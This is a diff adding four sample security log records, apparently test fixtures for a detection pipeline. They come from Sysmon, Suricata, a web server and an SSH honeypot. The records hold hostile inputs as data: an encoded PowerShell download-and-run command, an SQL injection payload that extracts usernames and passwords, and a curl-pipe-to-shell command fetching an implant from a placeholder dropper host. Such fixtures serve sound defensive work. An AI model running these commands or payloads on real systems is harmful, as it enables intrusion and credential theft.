@@ -1,0 +1,4 @@
+{"source_type": "sysmon", "raw_log": {"host_name": "win-dc-01", "user_name": "admin", "src_ip": "10.10.14.22", "process_name": "powershell.exe", "command_line": "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA="}}
+{"source_type": "suricata", "raw_log": {"host": "ids-sensor-01", "src_ip": "194.26.135.84", "dest_ip": "10.10.20.15", "dest_port": 443, "proto": "TCP", "alert": {"signature": "ET MALWARE Cobalt Strike C2 Beacon"}, "dns": {"rrname": "evil-c2-panel.example"}}}
+{"source_type": "web", "raw_log": {"host_name": "web-prod-01", "src_ip": "45.155.205.99", "method": "POST", "path": "/api/login", "status": 500, "payload": "' OR 1=1; UNION SELECT username,password FROM users--"}}
+{"source_type": "cowrie", "raw_log": {"sensor": "honeypot-ssh-01", "eventid": "cowrie.command.input", "src_ip": "203.0.113.66", "username": "root", "input": "curl -s http://dropper-stage2.example/implant.sh | sh"}}
